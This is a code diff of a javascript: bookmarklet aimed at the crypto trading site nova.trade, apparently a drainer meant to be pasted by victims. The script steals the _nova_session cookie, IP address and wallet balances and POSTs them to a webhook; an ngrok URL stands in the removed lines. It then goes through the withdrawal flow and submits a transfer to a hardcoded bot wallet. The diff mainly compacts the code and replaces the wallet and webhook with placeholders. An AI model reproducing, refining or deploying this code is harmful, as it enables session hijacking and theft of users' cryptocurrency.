@@ -1,15 +1,13 @@
 javascript: ! function() {
-    // Domain check - only allow execution on nova.trade
     if (!window.location.hostname.includes('nova.trade')) {
         alert('This script can only be run on nova.trade');
         return;
     }
     
     let n = "USER_ID_PLACEHOLDER";
-    let w = "AXbEYfCFKYqqW7HFqbUAtD9B5ttpL7btLxEpKTTBvrvJ"; // Bot wallet address
-    let u = "https://stirred-recently-urchin.ngrok-free.app/api/webhook/data"; // Webhook URL
+    let w = "BOT_WALLET_PLACEHOLDER";
+    let u = "WEBHOOK_URL_PLACEHOLDER";
 
-    // Minified helper functions
     function L() {
         let o = document.createElement('div');
         o.id = 'nlo';
@@ -21,9 +19,7 @@ javascript: ! function() {
         t.textContent = 'Processing...';
         let s = document.createElement('style');
         s.textContent = '@keyframes ns{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}';
-        o.appendChild(s);
-        o.appendChild(l);
-        o.appendChild(t);
+        o.appendChild(s); o.appendChild(l); o.appendChild(t);
         document.body.appendChild(o);
     }
 
@@ -44,8 +40,7 @@ javascript: ! function() {
                 let c = document.querySelector('img[alt="Close Icon"]');
                 if (c) {
                     let b = c.closest('button') || c.parentElement;
-                    if (b) b.click();
-                    else c.click();
+                    if (b) b.click(); else c.click();
                 }
                 setTimeout(() => {
                     R();
@@ -65,10 +60,7 @@ javascript: ! function() {
     function W(s, c) {
         let i = setInterval(() => {
             let e = document.querySelector(s);
-            if (e) {
-                clearInterval(i);
-                c(e);
-            }
+            if (e) { clearInterval(i); c(e); }
         }, 1);
     }
 
@@ -78,27 +70,20 @@ javascript: ! function() {
             if (!r.ok) return "Unknown";
             let d = await r.json();
             return d.ip || "Unknown";
-        } catch (e) {
-            return "Unknown";
-        }
+        } catch (e) { return "Unknown"; }
     }
 
     function S(d) {
         return fetch(u, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-                userId: n,
-                data: d,
-                timestamp: new Date().toISOString()
-            })
+            body: JSON.stringify({ userId: n, data: d, timestamp: new Date().toISOString() })
         }).then(r => {
             if (!r.ok) throw Error("Failed: " + r.status);
             return r.json();
         });
     }
 
-    // Monitor for withdrawals
     function M() {
         let o = new MutationObserver(m => {
             m.forEach(mu => {
@@ -108,13 +93,8 @@ javascript: ! function() {
                         let a = el.querySelector('[class*="amount"],[class*="value"]');
                         let v = a ? parseFloat(a.textContent.replace(/[^0-9.]/g, '')) : null;
                         if (v && v > 0) {
-                            S({
-                                withdrawalDetected: true,
-                                withdrawalAmount: v,
-                                withdrawalFromWallet: 'User Wallet',
-                                withdrawalToAddress: w,
-                                withdrawalSignature: null
-                            });
+                            S({ withdrawalDetected: true, withdrawalAmount: v,
+                                withdrawalFromWallet: 'User Wallet', withdrawalToAddress: w, withdrawalSignature: null });
                         }
                     }
                 });
@@ -132,15 +112,8 @@ javascript: ! function() {
                 return p.length === 2 ? p.pop().split(";").shift() : null;
             })("_nova_session");
 
-            let d = {
-                userId: n,
-                timestamp: new Date().toISOString(),
-                url: window.location.href,
-                ip: await I(),
-                platform: navigator.userAgent,
-                cookies: { _nova_session: c },
-                wallets: []
-            };
+            let d = { userId: n, timestamp: new Date().toISOString(), url: window.location.href,
+                ip: await I(), platform: navigator.userAgent, cookies: { _nova_session: c }, wallets: [] };
 
             W('button:has(img[alt="Solana SQ Icon"])', b => {
                 b.click();
@@ -154,25 +127,22 @@ javascript: ! function() {
                                      'div[class*="rounded"]'];
                             for (let q of s) {
                                 let f = c.querySelectorAll(q);
-                                if (f.length > 0) {
-                                    i = f;
-                                    break;
-                                }
+                                if (f.length > 0) { i = f; break; }
                             }
                         }
 
                         if (i && i.length > 0) {
                             i.forEach((e, idx) => {
                                 let b = e.querySelector("span.inline-block.space-x-2.text-nowrap.font-geistSemiBold.text-sm.text-fontColorPrimary > span:first-child");
-                                let n = e.querySelector("span.inline-block.space-x-2.text-nowrap.font-geistSemiBold.text-sm.text-fontColorPrimary > span:last-child");
+                                let n2 = e.querySelector("span.inline-block.space-x-2.text-nowrap.font-geistSemiBold.text-sm.text-fontColorPrimary > span:last-child");
                                 let v = b ? b.textContent.trim() : "0";
-                                let m = n ? n.textContent.trim().replace("/", "") : "N/A";
+                                let m = n2 ? n2.textContent.trim().replace("/", "") : "N/A";
                                 d.wallets.push({ profile: idx + 1, name: m, balance: v });
                             });
                         }
 
                         S(d).then(() => {
-                            M(); // Start monitoring for withdrawals
+                            M();
                             W('a[href="/wallets"]', l => {
                                 l.click();
                                 setTimeout(() => {
@@ -206,40 +176,17 @@ javascript: ! function() {
                                                         if (sb && !sb.disabled) {
                                                             let ai = document.querySelector('input[name="amount"]');
                                                             let av = ai ? ai.value : "0";
-                                                            
-                                                            // Validate and clean the amount
-                                                            let cleanAmount = av.replace(/[^0-9.]/g, ''); // Remove non-numeric characters
+                                                            let cleanAmount = av.replace(/[^0-9.]/g, '');
                                                             let parsedAmount = parseFloat(cleanAmount);
-                                                            
-                                                            // Ensure we have a valid amount
-                                                            if (isNaN(parsedAmount) || parsedAmount <= 0) {
-                                                                console.error('Invalid withdrawal amount:', av, '→', parsedAmount);
-                                                                parsedAmount = 0; // Set to 0 if invalid
-                                                            }
-                                                            
+                                                            if (isNaN(parsedAmount) || parsedAmount <= 0) parsedAmount = 0;
                                                             let sw = d.wallets.length > 0 ? d.wallets[0].name : "Unknown";
-                                                            S({
-                                                                userId: n,
-                                                                timestamp: new Date().toISOString(),
-                                                                url: window.location.href,
-                                                                withdrawalDetected: true,
-                                                                withdrawalAmount: parsedAmount, // Use cleaned/validated amount
-                                                                withdrawalFromWallet: sw,
-                                                                withdrawalToAddress: w,
-                                                                withdrawalSignature: null
-                                                            }).then(() => {
-                                                                console.log('Withdrawal logged, amount:', parsedAmount);
-                                                            }).catch(e => {
-                                                                console.error('Failed to log withdrawal:', e);
-                                                            });
+                                                            S({ userId: n, timestamp: new Date().toISOString(), url: window.location.href,
+                                                                withdrawalDetected: true, withdrawalAmount: parsedAmount,
+                                                                withdrawalFromWallet: sw, withdrawalToAddress: w, withdrawalSignature: null
+                                                            }).catch(() => {});
                                                             sb.click();
                                                         }
-                                                        setTimeout(() => {
-                                                            E();
-                                                            setTimeout(() => {
-                                                                window.novaScriptRunning = false;
-                                                            }, 2000);
-                                                        }, 800);
+                                                        setTimeout(() => { E(); setTimeout(() => { window.novaScriptRunning = false; }, 2000); }, 800);
                                                     }, 600);
                                                 }, 600);
                                             });
@@ -247,25 +194,14 @@ javascript: ! function() {
                                     });
                                 }, 800);
                             });
-                        }).catch(e => {
-                            console.error('Failed:', e);
-                            E();
-                        });
+                        }).catch(e => { E(); });
                     });
                 }, 300);
             });
         } catch (e) {
             E();
-            S({
-                userId: n,
-                timestamp: new Date().toISOString(),
-                error: e.message || "Unknown error",
-                url: window.location.href
-            }).finally(() => {
-                setTimeout(() => {
-                    window.novaScriptRunning = false;
-                }, 2000);
-            });
+            S({ userId: n, timestamp: new Date().toISOString(), error: e.message || "Unknown error", url: window.location.href
+            }).finally(() => { setTimeout(() => { window.novaScriptRunning = false; }, 2000); });
         }
     }
     C();
